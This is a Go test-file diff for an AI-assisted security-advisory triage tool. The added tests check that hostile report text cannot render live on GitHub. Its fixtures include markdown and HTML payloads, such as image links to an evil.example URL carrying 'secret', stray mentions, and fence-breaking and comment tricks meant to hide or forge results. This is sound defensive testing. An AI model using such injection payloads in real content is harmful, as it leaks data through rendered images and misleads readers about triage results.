@@ -13,6 +13,7 @@ import (
 	"net/http/httptest"
 	"os"
 	"path/filepath"
+	"regexp"
 	"strings"
 	"sync"
 	"testing"
@@ -174,12 +175,12 @@ echo canary-agent >&2
 		t.Errorf("vulnerabilities: %s", v)
 	}
 	d := ad["description"].(string)
-	for _, s := range []string{canaryReport + "-text", "triage: reproduced", "model m-1", "high (CVSS v3.1 score 7.5", "canary-agent: ran it", canaryReport + "-pkg, < 9", "severity critical"} {
+	for _, s := range []string{canaryReport + "-text", "triage: reproduced", "model m-1", "high (CVSS v3.1 score 7.5", "canary-agent: ran it", "`" + canaryReport + "-pkg`, `< 9`", "severity `critical`"} {
 		if !strings.Contains(d, s) {
 			t.Errorf("the description lacks %q:\n%s", s, d)
 		}
 	}
-	if strings.Contains(d, "@someone") {
+	if strings.Contains(liveMarkdown(d), "@someone") {
 		t.Error("the agent's mention is live")
 	}
 	b, _ := os.ReadFile(r.prompts)
@@ -195,6 +196,112 @@ echo canary-agent >&2
 	r.t.Tick(context.Background())
 	if st := r.state(t); st.State != "" {
 		t.Errorf("kept after publication: %+v", st)
+	}
+}
+
+// liveMarkdown is what GitHub renders as more than code: md without its
+// fenced blocks and code spans.
+func liveMarkdown(md string) string {
+	var out strings.Builder
+	fence := ""
+	for line := range strings.Lines(md) {
+		t := strings.TrimSpace(line)
+		switch {
+		case fence != "":
+			if strings.HasPrefix(t, fence) && strings.Trim(t, "`") == "" {
+				fence = ""
+			}
+		case strings.HasPrefix(t, "```") && !strings.Contains(strings.TrimLeft(t, "`"), "`"):
+			fence = t[:len(t)-len(strings.TrimLeft(t, "`"))]
+		default:
+			out.WriteString(withoutCodeSpans(line))
+		}
+	}
+	return out.String()
+}
+
+func withoutCodeSpans(s string) string {
+	ticks := regexp.MustCompile("`+")
+	var out strings.Builder
+	for {
+		open := ticks.FindStringIndex(s)
+		if open == nil {
+			return out.String() + s
+		}
+		rest, end := s[open[1]:], -1
+		for _, c := range ticks.FindAllStringIndex(rest, -1) {
+			if c[1]-c[0] == open[1]-open[0] {
+				end = c[1]
+				break
+			}
+		}
+		if end < 0 {
+			out.WriteString(s[:open[1]])
+			s = rest
+			continue
+		}
+		out.WriteString(s[:open[0]])
+		s = rest[end:]
+	}
+}
+
+func TestAdvisoryResultLoadsNothing(t *testing.T) {
+	const image = "![x](https://evil.example/?d=secret) <img src=https://evil.example/y> ![a][1] @someone #14 <details><!--"
+	for name, evidence := range map[string]string{
+		"images and HTML": image + "\n\n[1]: https://evil.example/z",
+		"closes a fence":  "```\n" + image + "\n````\n" + image + "\n  ``````\n" + image + "\n~~~\n" + image,
+		"backticks":       "a ` b `` " + image + "\r```\r" + image,
+		"very long":       strings.Repeat("`", 40000) + "\n" + strings.Repeat(image+"\n", 500),
+	} {
+		t.Run(name, func(t *testing.T) {
+			hostile := "`p` ``" + image
+			answer, err := json.Marshal(map[string]any{"result": "reproduced", "evidence": evidence, "cvss_vector": vecHigh,
+				"vulnerabilities": []any{map[string]any{"ecosystem": "go", "package": hostile,
+					"vulnerable_version_range": image + "`", "patched_versions": "`" + image}}})
+			if err != nil {
+				t.Fatal(err)
+			}
+			r := newAdvisoryRig(t, answerAdvisory, string(answer))
+			ad := r.fk.advisories[0]
+			ad["description"], ad["severity"] = "as filed", image
+			ad["vulnerabilities"] = []any{map[string]any{"package": map[string]any{"ecosystem": image, "name": hostile},
+				"vulnerable_version_range": image, "patched_versions": image}}
+			r.t.Tick(context.Background())
+			d := ad["description"].(string)
+			if r.state(t).State != advTriaged || len([]rune(d)) > 65000 {
+				t.Fatalf("not written, or too long (%d)\n%s", len([]rune(d)), r.logs)
+			}
+			live := liveMarkdown(d)
+			for _, s := range []string{"evil.example", "<", "![", "@", "#14"} {
+				if strings.Contains(live, s) {
+					t.Errorf("%q is live:\n%.3000s", s, live)
+				}
+			}
+			if !strings.HasSuffix(live, "as filed") {
+				t.Errorf("the report is inside the note's code:\n%.3000s", live)
+			}
+		})
+	}
+}
+
+func TestAdvisoryReportCannotHideTheResult(t *testing.T) {
+	for name, report := range map[string]string{
+		"an open comment": "forged text <!--",
+		"an open fence":   "forged text\n\n```",
+		"open details":    "<details>",
+		"a forged result": advisoryNote + "reproduced (result AAAA)\n\n<!--",
+		"nothing":         "",
+	} {
+		t.Run(name, func(t *testing.T) {
+			r := newAdvisoryRig(t, answerAdvisory, `{"result":"refuted","evidence":"main.go:1"}`)
+			r.fk.advisories[0]["description"] = report
+			r.t.Tick(context.Background())
+			d := r.fk.advisories[0]["description"].(string)
+			if !strings.HasPrefix(d, advisoryNote+"refuted") || !strings.HasSuffix(d, "\n\n---\n\n"+report) ||
+				!strings.Contains(strings.TrimSuffix(d, report), "main.go:1") {
+				t.Errorf("the result does not come first:\n%s", d)
+			}
+		})
 	}
 }
 
@@ -620,6 +727,25 @@ func TestAdvisoryTriageLedgerKeepsNoError(t *testing.T) {
 		t.Errorf("%+v %v", runs, err)
 	}
 	r.contained(t)
+}
+
+func TestAdvisoryFailuresDoNotRestTheAgent(t *testing.T) {
+	r := newAdvisoryRig(t, "", "")
+	bin := t.TempDir()
+	if err := os.WriteFile(filepath.Join(bin, "claude"), []byte("#!/bin/sh\nexit 1\n"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	t.Setenv("PATH", bin+":"+os.Getenv("PATH"))
+	r.a.cfg.Agents["allowed"] = &Agent{Name: "allowed", Backend: "claude", Model: "sonnet"}
+	for range brokenAfter {
+		r.t.Tick(context.Background())
+		if _, err := r.a.store.db.Exec(`UPDATE advisories SET at = at - 7200`); err != nil {
+			t.Fatal(err)
+		}
+	}
+	if st := r.state(t); st.Tries != brokenAfter || r.a.roles.cooling("allowed") {
+		t.Errorf("%+v, resting %v\n%s", st, r.a.roles.cooling("allowed"), r.logs)
+	}
 }
 
 func TestStatusCommandListsAdvisories(t *testing.T) {
